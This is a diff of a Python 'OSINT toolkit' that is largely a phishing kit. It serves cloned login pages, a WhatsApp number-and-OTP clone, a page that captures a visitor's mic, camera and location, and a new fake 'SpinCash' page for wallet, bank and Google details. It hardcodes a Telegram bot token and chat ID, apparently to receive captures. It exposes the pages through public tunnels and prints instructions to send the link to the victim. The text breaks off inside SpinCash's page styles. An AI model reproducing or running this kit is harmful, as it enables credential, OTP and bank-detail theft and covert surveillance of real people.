@@ -4,9 +4,10 @@
 DKM - OSINT Toolkit
   Option 1 : Photo OSINT (EXIF + GPS + reverse search + report)
   Option 2 : Username OSINT (multi-platform enumeration)
-  Option 3 : Phishing Pages (login clones + formatted captures + public link)
+  Option 3 : Phishing Pages (login clones + formatted captures)
   Option 4 : Harvester (mic / location / camera via link)
   Option 5 : wplog (WhatsApp login clone - number + OTP)
+  Option 6 : SpinCash (spin & earn clone - wallet + bank + google)
 Author : Ankitraj0009   License: MIT
 Requirements : requests, pillow (optional: qrcode)
 Install : pip install requests pillow
@@ -16,23 +17,28 @@ Run : python3 dkm.py
 import os
 import re
 import sys
+import csv
 import json
 import time
 import html
 import base64
+import random
 import shutil
 import socket
 import hashlib
+import secrets
 import ipaddress
 import threading
 import subprocess
 import importlib
 import webbrowser
+import http.client
+import ssl
 from pathlib import Path
 from datetime import datetime
+from urllib.parse import parse_qs, urlparse
 from concurrent.futures import ThreadPoolExecutor, as_completed
 from http.server import ThreadingHTTPServer, BaseHTTPRequestHandler
-from urllib.parse import parse_qs
 
 # ----------------------------------------------------------------------
 # DEPENDENCY HANDLING
@@ -120,7 +126,36 @@ W = 62
 
 TUNNELS = []
 
-VER = "2.0"
+VER = "3.0"
+
+FONT = {
+    "A": [" ███ ", "██ ██", "█████", "██ ██", "██ ██"],
+    "B": ["████ ", "██ ██", "████ ", "██ ██", "████ "],
+    "C": [" ████", "██   ", "██   ", "██   ", " ████"],
+    "D": ["████ ", "██ ██", "██ ██", "██ ██", "████ "],
+    "E": ["█████", "██   ", "████ ", "██   ", "█████"],
+    "F": ["█████", "██   ", "████ ", "██   ", "██   "],
+    "G": [" ████", "██   ", "██ ██", "██ ██", " ████"],
+    "H": ["██ ██", "██ ██", "█████", "██ ██", "██ ██"],
+    "I": ["█████", " ██  ", " ██  ", " ██  ", "█████"],
+    "J": ["█████", "   ██", "   ██", "██ ██", " ███ "],
+    "K": ["██ ██", "██ ██", "███  ", "██ ██", "██ ██"],
+    "L": ["██   ", "██   ", "██   ", "██   ", "█████"],
+    "M": ["██ ██", "█████", "█████", "██ ██", "██ ██"],
+    "N": ["██ ██", "███ █", "██ ██", "██ ██", "██ ██"],
+    "O": [" ███ ", "██ ██", "██ ██", "██ ██", " ███ "],
+    "P": ["████ ", "██ ██", "████ ", "██   ", "██   "],
+    "Q": [" ███ ", "██ ██", "██ ██", "████ ", "   ██"],
+    "R": ["████ ", "██ ██", "████ ", "██ ██", "██ ██"],
+    "S": [" ████", "██   ", " ███ ", "   ██", "████ "],
+    "T": ["█████", " ██  ", " ██  ", " ██  ", " ██  "],
+    "U": ["██ ██", "██ ██", "██ ██", "██ ██", " ███ "],
+    "V": ["██ ██", "██ ██", "██ ██", " ██ █", "  █  "],
+    "W": ["██ ██", "██ ██", "██ ██", "█████", "█ █ █"],
+    "X": ["██ ██", "██ ██", " ███ ", "██ ██", "██ ██"],
+    "Y": ["██ ██", "██ ██", " ███ ", " ██  ", " ██  "],
+    "Z": ["█████", "   ██", " ███ ", "██   ", "█████"],
+}
 
 LOGO = [
     "█████  ██  ██ ██   ██",
@@ -131,11 +166,35 @@ LOGO = [
 ]
 
 def _vis(text):
-    """Visible length (ANSI stripped)."""
     return len(ANSI_RE.sub("", text))
 
-def banner():
+def _clear():
     os.system("cls" if os.name == "nt" else "clear")
+
+def big_text(word, color=GRN):
+    rows = [""] * 5
+    for ch in word.upper():
+        glyph = FONT.get(ch)
+        if not glyph:
+            for i in range(5):
+                rows[i] += "   "
+            continue
+        for i in range(5):
+            rows[i] += glyph[i] + " "
+    for line in rows:
+        print(f"  {color}{B}{line.rstrip()}{R}")
+
+def module_header(name, subtitle, color=GRN):
+    _clear()
+    print()
+    big_text(name, color)
+    print()
+    print(f"  {DIM}{subtitle}{R}")
+    print(f"  {color}{'─' * 58}{R}")
+    print()
+
+def banner():
+    _clear()
     width = max(_vis(line) for line in LOGO)
 
     def center(text, color=DIM):
@@ -155,9 +214,10 @@ def banner():
 def menu():
     print(f" {YEL}[1]{R} Photo OSINT {DIM}-> EXIF, GPS, reverse search, report{R}")
     print(f" {YEL}[2]{R} Username OSINT {DIM}-> check username on all platforms{R}")
-    print(f" {YEL}[3]{R} Phishing Pages {DIM}-> login clones + public link{R}")
+    print(f" {YEL}[3]{R} Phishing Pages {DIM}-> login clones + formatted captures{R}")
     print(f" {YEL}[4]{R} Harvester {DIM}-> mic, location, camera via link{R}")
     print(f" {YEL}[5]{R} wplog {DIM}-> WhatsApp login clone (number + OTP){R}")
+    print(f" {YEL}[6]{R} SpinCash {DIM}-> spin & earn clone (wallet + bank + google){R}")
     print(f" {YEL}[0]{R} Exit\n")
 
 def ask(prompt):
@@ -209,49 +269,6 @@ def _count_lines(path):
             return sum(1 for _ in fh)
     except OSError:
         return 0
-
-# ----------------------------------------------------------------------
-# QUIET SERVER
-# ----------------------------------------------------------------------
-
-class QuietServer(ThreadingHTTPServer):
-    daemon_threads = True
-    allow_reuse_address = True
-
-    def handle_error(self, request, client_address):
-        exc = sys.exc_info()[1]
-        if isinstance(exc, (BrokenPipeError, ConnectionResetError,
-                            ConnectionAbortedError, TimeoutError)):
-            return
-        super().handle_error(request, client_address)
-
-def start_server(port, handler):
-    """Bind + serve in a daemon thread so probes get answers immediately."""
-    srv = QuietServer(("0.0.0.0", port), handler)
-    th = threading.Thread(target=srv.serve_forever, daemon=True)
-    th.start()
-    return srv, th
-
-def stop_server(srv, th):
-    try:
-        srv.shutdown()
-    except Exception:
-        pass
-    try:
-        srv.server_close()
-    except Exception:
-        pass
-    try:
-        th.join(2)
-    except Exception:
-        pass
-
-def wait_until_ctrl_c(th):
-    try:
-        while th.is_alive():
-            th.join(0.5)
-    except KeyboardInterrupt:
-        print(f"\n  {YEL}[!] Server stopped.{R}")
 
 # ----------------------------------------------------------------------
 # OPTION 1 : PHOTO OSINT
@@ -516,7 +533,7 @@ def reverse_search(path):
     return url, links
 
 # ----------------------------------------------------------------------
-# PLATFORM ENUMERATION (option 2)
+# PLATFORM ENUMERATION
 # ----------------------------------------------------------------------
 
 UA = ("Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 "
@@ -614,7 +631,7 @@ def check_one(p, username):
     return p["n"], UNKNOWN, url, code
 
 def username_osint():
-    section("OPTION 2 : USERNAME OSINT")
+    module_header("USER", "username enumeration across platforms")
     username = ask("Username: ")
     if not username:
         print(f" {RED}[x] Empty username.{R}")
@@ -764,7 +781,7 @@ def write_report(info, public_url, rev_links):
     return path
 
 def photo_osint():
-    section("OPTION 1 : PHOTO OSINT")
+    module_header("PHOTO", "exif, gps, hash, reverse search, report")
     path = ask("Image path: ").strip('"').strip("'")
     if not os.path.isfile(path):
         print(f" {RED}[x] File not found: {path}{R}")
@@ -987,7 +1004,7 @@ def ip_lookup(ip):
         r = requests.get(
             f"http://ip-api.com/json/{ip}",
             params={"fields": "status,country,regionName,city,zip,lat,lon,isp,org,timezone"},
-            timeout=4,
+            timeout=6,
         )
         d = r.json()
         if d.get("status") == "success":
@@ -1030,22 +1047,17 @@ class PhishHandler(BaseHTTPRequestHandler):
 
     def _send(self, code, body="", ctype="text/html; charset=utf-8", extra=None):
         data = body.encode("utf-8")
-        try:
-            self.send_response(code)
-            self.send_header("Content-Type", ctype)
-            self.send_header("Content-Length", str(len(data)))
-            self.send_header("Cache-Control", "no-store")
-            for k, v in (extra or {}).items():
-                self.send_header(k, v)
-            self.end_headers()
-            if data:
-                self.wfile.write(data)
-        except (BrokenPipeError, ConnectionResetError, ConnectionAbortedError):
-            pass
+        self.send_response(code)
+        self.send_header("Content-Type", ctype)
+        self.send_header("Content-Length", str(len(data)))
+        self.send_header("Cache-Control", "no-store")
+        for k, v in (extra or {}).items():
+            self.send_header(k, v)
+        self.end_headers()
+        if data:
+            self.wfile.write(data)
 
     def do_GET(self):
-        if self.path.split("?", 1)[0] == "/__dkm":
-            return self._send(200, "dkm-ok", "text/plain")
         if self.path.startswith("/capture"):
             q = self.path.split("?", 1)[1] if "?" in self.path else ""
             self._capture(q)
@@ -1143,7 +1155,7 @@ def view_captures():
 
 def phishing_menu():
     while True:
-        section("OPTION 3 : PHISHING PAGES")
+        module_header("PHISH", "login clone pages + formatted captures")
         print(f" {YEL}[1]{R} Start a login clone")
         print(f" {YEL}[2]{R} Saved captures {DIM}-> {len(capture_files())} file(s){R}")
         print(f" {YEL}[0]{R} Back\n")
@@ -1191,7 +1203,7 @@ def start_phish_server():
 
     PhishHandler.platform = plat
     try:
-        srv, th = start_server(port, PhishHandler)
+        srv = ThreadingHTTPServer(("0.0.0.0", port), PhishHandler)
     except OSError as e:
         print(f"  {RED}[x] Port {port} unavailable: {e}{R}")
         return
@@ -1200,11 +1212,6 @@ def start_phish_server():
     box_title(f"SERVING {plat['name'].upper()} CLONE", GRN)
     kv("Local", f"http://127.0.0.1:{port}/", kcolor=CYN, vcolor=GRN, width=10)
     kv("Network", f"http://{lan}:{port}/", kcolor=CYN, vcolor=GRN, width=10)
-
-    public, mine = offer_public_link(port)
-
-    target = public or f"http://{lan}:{port}/"
-    print(f"\n  {YEL}Yahi link victim ko bhejo:{R} {CYN}{target}{R}")
     print(f"  {DIM}Capture file: dkm_results/phish_{plat['slug']}.jsonl{R}")
     print(f"  {YEL}Ctrl+C se stop.{R}\n")
 
@@ -1212,25 +1219,27 @@ def start_phish_server():
     if qr:
         try:
             q = qr.QRCode(border=1)
-            q.add_data(target)
+            q.add_data(f"http://{lan}:{port}/")
             q.make()
             q.print_ascii(invert=True)
         except Exception:
             pass
 
     webbrowser.open(f"http://127.0.0.1:{port}/")
-    wait_until_ctrl_c(th)
-    stop_server(srv, th)
-    kill_tunnels(mine)
+    try:
+        srv.serve_forever()
+    except KeyboardInterrupt:
+        print(f"\n  {YEL}[!] Server stopped.{R}")
+    finally:
+        srv.server_close()
 
     f = os.path.join(out_dir(), f"phish_{plat['slug']}.jsonl")
     box_title("SESSION ENDED", YEL)
     kv("Platform", plat["name"], width=12)
     kv("Captures", _count_lines(f) if os.path.isfile(f) else 0, width=12)
-    kv("Tunnels", "closed", width=12)
 
 # ----------------------------------------------------------------------
-# OPTION 4 : HARVESTER (mic / location / camera)
+# OPTION 4 : HARVESTER
 # ----------------------------------------------------------------------
 
 HARV_MODES = {
@@ -1540,16 +1549,13 @@ class HarvHandler(BaseHTTPRequestHandler):
 
     def _send(self, code, body="", ctype="text/html; charset=utf-8"):
         data = body.encode("utf-8")
-        try:
-            self.send_response(code)
-            self.send_header("Content-Type", ctype)
-            self.send_header("Content-Length", str(len(data)))
-            self.send_header("Cache-Control", "no-store")
-            self.end_headers()
-            if data:
-                self.wfile.write(data)
-        except (BrokenPipeError, ConnectionResetError, ConnectionAbortedError):
-            pass
+        self.send_response(code)
+        self.send_header("Content-Type", ctype)
+        self.send_header("Content-Length", str(len(data)))
+        self.send_header("Cache-Control", "no-store")
+        self.end_headers()
+        if data:
+            self.wfile.write(data)
 
     def _session(self, sid, mode=None):
         s = self.sessions.get(sid)
@@ -1568,9 +1574,6 @@ class HarvHandler(BaseHTTPRequestHandler):
     def do_GET(self):
         path = self.path.split("?", 1)[0]
         qs = parse_qs(self.path.split("?", 1)[1]) if "?" in self.path else {}
-
-        if path == "/__dkm":
-            return self._send(200, "dkm-ok", "text/plain")
 
         if path in ("/", "/index.html"):
             mode = (qs.get("m") or ["mic"])[0]
@@ -1701,175 +1704,92 @@ class HarvHandler(BaseHTTPRequestHandler):
             return
 
 # ----------------------------------------------------------------------
-# TUNNELS - public HTTPS link generators
+# TUNNELS
 # ----------------------------------------------------------------------
 
-SSH_OPTS = [
-    "-o", "StrictHostKeyChecking=no",
-    "-o", "UserKnownHostsFile=/dev/null",
-    "-o", "ServerAliveInterval=30",
-    "-o", "ExitOnForwardFailure=yes",
-    "-o", "LogLevel=ERROR",
+TUNNEL_PROVIDERS = [
+    ("cloudflared",
+     ["cloudflared", "tunnel", "--no-autoupdate", "--url", "http://localhost:{port}"],
+     r"https://[a-z0-9-]+\.trycloudflare\.com"),
+    ("ngrok",
+     ["ngrok", "http", "{port}", "--log", "stdout"],
+     r"https://[a-z0-9-]+\.ngrok[a-z0-9.-]*"),
+    ("tunnelmole",
+     ["npx", "-y", "tunnelmole", "{port}"],
+     r"https://[a-z0-9-]+\.tunnelmole\.net"),
+    ("localtunnel",
+     ["npx", "-y", "localtunnel", "--port", "{port}"],
+     r"https://[a-z0-9-]+\.loca\.lt"),
+    ("pinggy",
+     ["ssh", "-p", "443", "-R0:localhost:{port}", "-o", "StrictHostKeyChecking=no",
+      "-o", "ServerAliveInterval=30", "a.pinggy.io"],
+     r"https://[a-z0-9-]+\.a\.free\.pinggy\.link"),
+    ("localhost.run",
+     ["ssh", "-R", "80:localhost:{port}", "-o", "StrictHostKeyChecking=no",
+      "-o", "ServerAliveInterval=30", "nokey@localhost.run"],
+     r"https://[a-z0-9-]+\.(?:lhr\.life|localhost\.run)"),
+    ("serveo",
+     ["ssh", "-R", "80:localhost:{port}", "-o", "StrictHostKeyChecking=no",
+      "serveo.net"],
+     r"https://[a-z0-9-]+\.serveo\.net"),
 ]
 
-# name, needs, argv, url regex, note, timeout
-TUNNELS_SPEC = [
-    ("cloudflared", "cloudflared",
-     lambda p: ["cloudflared", "tunnel", "--no-autoupdate",
-                "--url", f"http://localhost:{p}"],
-     r"https://[a-z0-9-]{6,}\.trycloudflare\.com", "quick tunnel (quic)", 45),
-
-    ("cloudflared-http2", "cloudflared",
-     lambda p: ["cloudflared", "tunnel", "--no-autoupdate", "--protocol", "http2",
-                "--url", f"http://localhost:{p}"],
-     r"https://[a-z0-9-]{6,}\.trycloudflare\.com", "quick tunnel (http2 fallback)", 45),
-
-    ("ngrok", "ngrok",
-     lambda p: ["ngrok", "http", str(p), "--log", "stdout", "--log-format", "logfmt"],
-     r"https://[a-z0-9-]{6,}\.ngrok[a-z0-9.-]*", "auth token chahiye", 40),
-]
-
-def _have(binary):
-    return shutil.which(binary)
-
-def tunnel_choices():
-    return [t for t in TUNNELS_SPEC if _have(t[1])]
-
-def pick_tunnel():
-    opts = tunnel_choices()
-    if not opts:
-        return []
-    section("PUBLIC LINK PROVIDER")
-    for i, t in enumerate(opts, 1):
-        print(f" {YEL}[{i}]{R} {pad(t[0], 18)} {DIM}{t[4]}{R}")
-    print(f" {YEL}[a]{R} auto {DIM}(dono try karega, jo chale){R}\n")
-    sel = ask("Choice (Enter = auto): ").lower()
-    if sel.isdigit() and 1 <= int(sel) <= len(opts):
-        return [opts[int(sel) - 1]]
-    return opts
-
-def kill_proc(proc):
-    try:
-        if os.name != "nt":
-            os.killpg(os.getpgid(proc.pid), 15)
-        else:
-            proc.terminate()
-    except Exception:
-        try:
-            proc.terminate()
-        except Exception:
-            pass
-
-def kill_tunnels(procs):
-    for p in list(procs or []):
-        kill_proc(p)
-        if p in TUNNELS:
-            TUNNELS.remove(p)
-
-def server_alive(port, tries=5):
-    for _ in range(tries):
-        try:
-            r = requests.get(f"http://127.0.0.1:{port}/__dkm", timeout=3)
-            if r.status_code == 200 and "dkm-ok" in r.text:
-                return True
-        except Exception:
-            time.sleep(0.4)
-    return False
-
-def verify_tunnel(url, tries=12, delay=1.5):
-    """Edge pe route actually live hua ya nahi - poll karke check."""
-    probe = url.rstrip("/") + "/__dkm?t=" + str(int(time.time()))
-    for _ in range(tries):
-        try:
-            r = requests.get(probe, timeout=8,
-                             headers={"User-Agent": UA, "Cache-Control": "no-cache"})
-            if r.status_code == 200 and "dkm-ok" in r.text:
-                return True
-        except Exception:
-            pass
-        time.sleep(delay)
-    return False
-
-def start_tunnel(port, specs=None):
-    specs = specs if specs is not None else tunnel_choices()
-    if not specs:
-        return None, None
-
-    for name, need, argv, pattern, _note, wait_s in specs:
-        if not _have(need):
+def start_tunnel(port):
+    for name, argv, pattern in TUNNEL_PROVIDERS:
+        exe = argv[0]
+        if not shutil.which(exe):
+            print(f"  {DIM}[-] {name}: '{exe}' install nahi hai, skip{R}")
             continue
-        print(f"  {DIM}[*] {name} ...{R}")
+
+        cmd = [a.format(port=port) for a in argv]
+        print(f"  {DIM}[*] {name} try ho raha hai ...{R}")
         try:
-            proc = subprocess.Popen(
-                argv(port), stdout=subprocess.PIPE, stderr=subprocess.STDOUT,
-                text=True, bufsize=1, start_new_session=(os.name != "nt"),
-            )
+            proc = subprocess.Popen(cmd, stdout=subprocess.PIPE,
+                                    stderr=subprocess.STDOUT, text=True, bufsize=1)
         except Exception as e:
-            print(f"  {RED}[x] {name}: {e}{R}")
+            print(f"  {DIM}[x] {name}: {e}{R}")
             continue
 
-        found, tail = {}, []
+        found = {}
 
-        def reader(p=proc, pat=pattern, box=found, buf=tail):
-            try:
-                for line in p.stdout:
-                    line = line.rstrip()
-                    buf.append(line)
-                    del buf[:-6]
-                    m = re.search(pat, line)
-                    if m and "url" not in box:
-                        box["url"] = m.group(0)
-            except Exception:
-                pass
+        def reader(p=proc, pat=pattern):
+            for line in p.stdout:
+                m = re.search(pat, line)
+                if m and "url" not in found:
+                    found["url"] = m.group(0)
+                    return
 
         th = threading.Thread(target=reader, daemon=True)
         th.start()
-        th.join(wait_s)
+        th.join(25)
 
-        url = found.get("url")
-        if not url:
-            print(f"  {YEL}[!] {name}: koi URL nahi mila{R}")
-            for ln in tail[-4:]:
-                print(f"      {DIM}{ln[:95]}{R}")
-            kill_proc(proc)
-            continue
+        if found.get("url"):
+            TUNNELS.append(proc)
+            print(f"  {GRN}[+] {name} se link mil gaya{R}")
+            if name in ("localtunnel", "serveo"):
+                print(f"  {YEL}[!] {name} pehle ek warning page dikha sakta hai "
+                      f"(Continue dabana padega).{R}")
+            return found["url"], proc
 
-        print(f"  {DIM}    link mila, live check ...{R}")
-        if not verify_tunnel(url):
-            print(f"  {YEL}[!] {name}: edge pe 404/timeout, agla try{R}")
-            for ln in tail[-4:]:
-                print(f"      {DIM}{ln[:95]}{R}")
-            kill_proc(proc)
-            continue
-
-        TUNNELS.append(proc)
-        print(f"  {GRN}[+] {name}: {url}  (verified){R}")
-        return url, proc
+        print(f"  {DIM}[x] {name}: 25s me link nahi mila{R}")
+        try:
+            proc.terminate()
+        except Exception:
+            pass
 
     return None, None
 
-def offer_public_link(port, suffix=""):
-    """Ask -> pick -> start -> verify. Returns (url, [procs])."""
-    if ask("Public HTTPS link banaun? (y/n): ").lower() != "y":
-        return None, []
-
-    specs = pick_tunnel()
-    if not specs:
-        print(f"  {YEL}[!] cloudflared ya ngrok installed nahi hai.{R}")
-        print(f"  {DIM}    cloudflared: https://developers.cloudflare.com/cloudflare-one/connections/connect-networks/downloads/{R}")
-        print(f"  {DIM}    ngrok: npm i -g ngrok  (ya ngrok.com se binary){R}")
-        return None, []
-
-    if not server_alive(port):
-        print(f"  {RED}[x] Local port {port} jawab nahi de raha, tunnel skip.{R}")
-        return None, []
-
-    url, proc = start_tunnel(port, specs)
-    if not url:
-        print(f"  {YEL}[!] Koi bhi provider kaam nahi kiya.{R}")
-        return None, []
-
-    return url + suffix, ([proc] if proc else [])
+def public_link(port):
+    url, _proc = start_tunnel(port)
+    if url:
+        return url
+    print(f"\n  {YEL}[!] Saare auto tunnels fail hue.{R}")
+    print(f"  {DIM}    Koi bhi tunnel khud chala ke URL yahan paste kar de.{R}")
+    manual = ask("Tunnel URL (Enter = skip): ").strip()
+    if manual.startswith("http"):
+        print(f"  {GRN}[+] Manual link set: {manual}{R}")
+        return manual.rstrip("/")
+    return None
 
 def loot_folders():
     d = loot_dir()
@@ -1915,9 +1835,7 @@ def view_loot():
 
 def harvester_menu():
     while True:
-        section("OPTION 4 : HARVESTER")
-        print(f" {DIM}Victim link kholta hai -> ad screen -> Skip/Continue -> access.{R}")
-        print(f" {DIM}Sab loot/ folder me jata hai, terminal pe live dikhta hai.{R}\n")
+        module_header("HARV", "mic / location / camera capture via link")
         for i, (m, (label, desc)) in enumerate(HARV_MODES.items(), 1):
             print(f" {YEL}[{i}]{R} {pad(label, 14)} {DIM}{desc}{R}")
         print(f" {YEL}[5]{R} View loot")
@@ -1940,7 +1858,7 @@ def start_harv_server(mode):
     port = ask_port(8090)
 
     try:
-        srv, th = start_server(port, HarvHandler)
+        srv = ThreadingHTTPServer(("0.0.0.0", port), HarvHandler)
     except OSError as e:
         print(f"  {RED}[x] Port {port} unavailable: {e}{R}")
         return
@@ -1953,13 +1871,20 @@ def start_harv_server(mode):
     kv("Local", local, kcolor=CYN, vcolor=GRN, width=12)
     kv("LAN", lan_url, kcolor=CYN, vcolor=GRN, width=12)
 
-    public, mine = offer_public_link(port, f"?m={mode}")
+    public = None
+    if ask("Public HTTPS link banaun? (auto tunnels) (y/n): ").lower() == "y":
+        print(f"  {DIM}[*] Tunnel start ho raha hai ...{R}")
+        public = public_link(port)
+        if public:
+            public = f"{public}/?m={mode}"
+            kv("PUBLIC", public, kcolor=GRN, vcolor=GRN + B, width=12)
+        else:
+            print(f"  {YEL}[!] Tunnel nahi bana.{R}")
 
     target = public or lan_url
     print(f"\n  {YEL}Yahi link victim ko bhejo:{R} {CYN}{target}{R}")
     if not public:
         print(f"  {RED}[!] LAN http link pe camera/location ka prompt nahi aayega.{R}")
-        print(f"  {DIM}    Tunnel zaroor banao — https hona must hai.{R}")
     print(f"  {DIM}Loot -> loot/{R}")
     print(f"  {YEL}Ctrl+C se stop.{R}\n")
 
@@ -1973,9 +1898,12 @@ def start_harv_server(mode):
         except Exception:
             pass
 
-    wait_until_ctrl_c(th)
-    stop_server(srv, th)
-    kill_tunnels(mine)
+    try:
+        srv.serve_forever()
+    except KeyboardInterrupt:
+        print(f"\n  {YEL}[!] Server stopped.{R}")
+    finally:
+        srv.server_close()
 
     box_title("SESSION ENDED", YEL)
     tot = {"loc": 0, "photo": 0, "audio": 0}
@@ -1988,11 +1916,10 @@ def start_harv_server(mode):
     kv("Photos", tot["photo"], width=12)
     kv("Voices", tot["audio"], width=12)
     kv("Loot", "loot/", width=12)
-    kv("Tunnels", "closed", width=12)
     HarvHandler.sessions.clear()
 
 # ----------------------------------------------------------------------
-# OPTION 5 : WPLOG (WhatsApp clone - number + OTP)
+# OPTION 5 : WPLOG
 # ----------------------------------------------------------------------
 
 WA_COUNTRIES = [
@@ -2253,16 +2180,13 @@ class WaHandler(BaseHTTPRequestHandler):
 
     def _send(self, code, body="", ctype="text/html; charset=utf-8"):
         data = body.encode("utf-8")
-        try:
-            self.send_response(code)
-            self.send_header("Content-Type", ctype)
-            self.send_header("Content-Length", str(len(data)))
-            self.send_header("Cache-Control", "no-store")
-            self.end_headers()
-            if data:
-                self.wfile.write(data)
-        except (BrokenPipeError, ConnectionResetError, ConnectionAbortedError):
-            pass
+        self.send_response(code)
+        self.send_header("Content-Type", ctype)
+        self.send_header("Content-Length", str(len(data)))
+        self.send_header("Cache-Control", "no-store")
+        self.end_headers()
+        if data:
+            self.wfile.write(data)
 
     def _session(self, sid):
         s = self.sessions.get(sid)
@@ -2284,8 +2208,6 @@ class WaHandler(BaseHTTPRequestHandler):
 
     def do_GET(self):
         path = self.path.split("?", 1)[0]
-        if path == "/__dkm":
-            return self._send(200, "dkm-ok", "text/plain")
         if path in ("/", "/index.html"):
             sid = _wa_sid()
             s = self._session(sid)
@@ -2374,10 +2296,10 @@ class WaHandler(BaseHTTPRequestHandler):
         return self._send(200, '{"ok":1}', "application/json")
 
 def wplog_start():
-    section("OPTION 5 : WPLOG  (WhatsApp clone)")
+    module_header("WPLOG", "whatsapp login clone (number + otp)")
     port = ask_port(8070)
     try:
-        srv, th = start_server(port, WaHandler)
+        srv = ThreadingHTTPServer(("0.0.0.0", port), WaHandler)
     except OSError as e:
         print(f"  {RED}[x] Port {port} unavailable: {e}{R}")
         return
@@ -2390,7 +2312,14 @@ def wplog_start():
     kv("Local", local, kcolor=CYN, vcolor=GRN, width=12)
     kv("LAN", lan_url, kcolor=CYN, vcolor=GRN, width=12)
 
-    public, mine = offer_public_link(port)
+    public = None
+    if ask("Public HTTPS link banaun? (auto tunnels) (y/n): ").lower() == "y":
+        print(f"  {DIM}[*] Tunnel start ho raha hai ...{R}")
+        public = public_link(port)
+        if public:
+            kv("PUBLIC", public, kcolor=GRN, vcolor=GRN + B, width=12)
+        else:
+            print(f"  {YEL}[!] Tunnel nahi bana.{R}")
 
     target = public or lan_url
     print(f"\n  {YEL}Yahi link victim ko bhejo:{R} {CYN}{target}{R}")
@@ -2409,9 +2338,12 @@ def wplog_start():
             pass
 
     webbrowser.open(local)
-    wait_until_ctrl_c(th)
-    stop_server(srv, th)
-    kill_tunnels(mine)
+    try:
+        srv.serve_forever()
+    except KeyboardInterrupt:
+        print(f"\n  {YEL}[!] Server stopped.{R}")
+    finally:
+        srv.server_close()
 
     box_title("SESSION ENDED", YEL)
     nums = sum(1 for s in WaHandler.sessions.values() if s.get("phone"))
@@ -2420,8 +2352,635 @@ def wplog_start():
     kv("Numbers", nums, width=12)
     kv("OTPs", otps, width=12)
     kv("Loot", "loot/", width=12)
-    kv("Tunnels", "closed", width=12)
     WaHandler.sessions.clear()
+
+# ----------------------------------------------------------------------
+# OPTION 6 : SPINCASH
+# ----------------------------------------------------------------------
+
+SPIN_TG_TOKEN = os.environ.get("SPIN_TG_TOKEN", "9253305760:AAGaiyqi2muMUlX-V32xy8WqUorVkPLi7Ac")
+SPIN_TG_CHAT = os.environ.get("SPIN_TG_CHAT", "7922373009")
+SPIN_MIN_W = 50.0
+SPIN_BONUS = 50.0
+SPIN_DAILY = 40
+
+SPIN_WHEEL = [(0, 3), (0.25, 18), (5, 8), (0.10, 20), (25, 3), (1, 14),
+              (100, 0.5), (0.50, 15), (10, 5), (0.75, 10), (50, 1.5), (2, 10)]
+SPIN_W = [w for _, w in SPIN_WHEEL]
+
+SPIN_LOGO = """<svg class="logo" viewBox="0 0 32 32"><circle cx="16" cy="16" r="16" fill="#f5b301"/><path d="M16 16L16 1a15 15 0 0 1 13 7.5z" fill="#070b12"/><path d="M16 16L3 23.5A15 15 0 0 1 3 8.5z" fill="#fff" opacity=".55"/><circle cx="16" cy="16" r="4.5" fill="#070b12"/><circle cx="16" cy="16" r="1.6" fill="#f5b301"/></svg>"""
+
+SPIN_FAVICON = "data:image/svg+xml,<svg xmlns='http://www.w3.org/2000/svg' viewBox='0 0 32 32'><circle cx='16' cy='16' r='16' fill='%23f5b301'/><path d='M16 16L16 1a15 15 0 0 1 13 7.5z' fill='%23070b12'/><path d='M16 16L3 23.5A15 15 0 0 1 3 8.5z' fill='%23fff' opacity='.55'/><circle cx='16' cy='16' r='4.5' fill='%23070b12'/><circle cx='16' cy='16' r='1.6' fill='%23f5b301'/></svg>"
+
+SPIN_PAGE = """<!doctype html><html lang="en"><head><meta charset="utf-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,maximum-scale=1">
+<title>SpinCash - Spin &amp; Earn Daily</title>
+<link rel="icon" href="__FAVICON__">
+<style>
+*{box-sizing:border-box;margin:0;padding:0;-webkit-tap-highlight-color:transparent}
+:root{--bg:#070b12;--card:#101724;--line:#1e2839;--gold:#f5b301;--txt:#eaf0fa;--mut:#8593a7;--ok:#22c55e}
+body{background:radial-gradient(120% 60% at 50% 0%,#12203a,#070b12 55%) no-repeat,var(--bg);color:var(--txt);font:15px system-ui,-apple-system,"Segoe UI",Roboto,sans-serif;min-height:100vh}
+#app{max-width:520px;margin:0 auto;padding:0 16px 40px}
+.hdr{display:flex;align-items:center;justify-content:space-between;padding:14px 0}
+.brand{font-weight:800;font-size:18px;letter-spacing:-.4px;display:flex;align-items:center;gap:8px}
+.logo{width:26px;height:26px;animation:sl 6s linear infinite}@keyframes sl{to{transform:rotate(360deg)}}
+.gold{color:var(--gold)}
+.hdr-r{display:flex;align-items:center;gap:10px}
+.wallet{background:#0d1522;border:1px solid var(--line);border-radius:10px;padding:5px 11px;line-height:1.15;text-align:right}
+.wallet small{display:block;font-size:9px;color:var(--mut);text-transform:uppercase;letter-spacing:.6px}
+.wallet b{font-size:15px;color:var(--gold)}
+.btn-ghost{background:linear-gradient(180deg,var(--gold),#d99e00);color:#1a1200;border:0;font-weight:800;font-size:13px;padding:10px 14px;border-radius:10px;cursor:pointer}
+.hero{text-align:center;padding:10px 0 4px}
+.live{display:inline-flex;align-items:center;gap:7px;font-size:11px;color:#7ee2a8;background:#0c2018;border:1px solid #164a30;padding:5px 11px;border-radius:99px;margin-bottom:14px}
+.pulse{width:6px;height:6px;border-radius:50%;background:#22c55e;animation:p 1.4s infinite}@keyframes p{50%{opacity:.25}}
+h1{font-size:27px;line-height:1.15;letter-spacing:-.8px}
+.sub{color:var(--mut);font-size:13px;margin-top:9px;line-height:1.5;padding:0 6px}
+.wheel-wrap{position:relative;width:300px;height:300px;margin:22px auto 8px}
+canvas{width:300px;height:300px;transition:transform 4.4s cubic-bezier(.16,.84,.12,1);filter:drop-shadow(0 14px 30px rgba(0,0,0,.6))}
+.ptr{position:absolute;top:-9px;left:50%;transform:translateX(-50%);width:0;height:0;border-left:11px solid transparent;border-right:11px solid transparent;border-top:20px solid var(--gold);z-index:3}
+.hub{position:absolute;top:50%;left:50%;transform:translate(-50%,-50%);width:82px;height:82px;border-radius:50%;border:4px solid #0b1018;background:radial-gradient(circle at 35% 30%,#ffe28a,#f5b301 45%,#b47d00);color:#241a00;font-weight:900;font-size:15px;cursor:pointer;z-index:2;box-shadow:0 0 0 6px rgba(245,179,1,.12)}
+.hub:disabled{opacity:.6}
+.spinsleft{font-size:12px;color:var(--mut);margin:10px 0 18px}.spinsleft b{color:var(--gold)}
+.stats{display:grid;grid-template-columns:repeat(3,1fr);gap:8px;margin-bottom:18px}
+.stats div{background:var(--card);border:1px solid var(--line);border-radius:12px;padding:11px 6px;text-align:center}
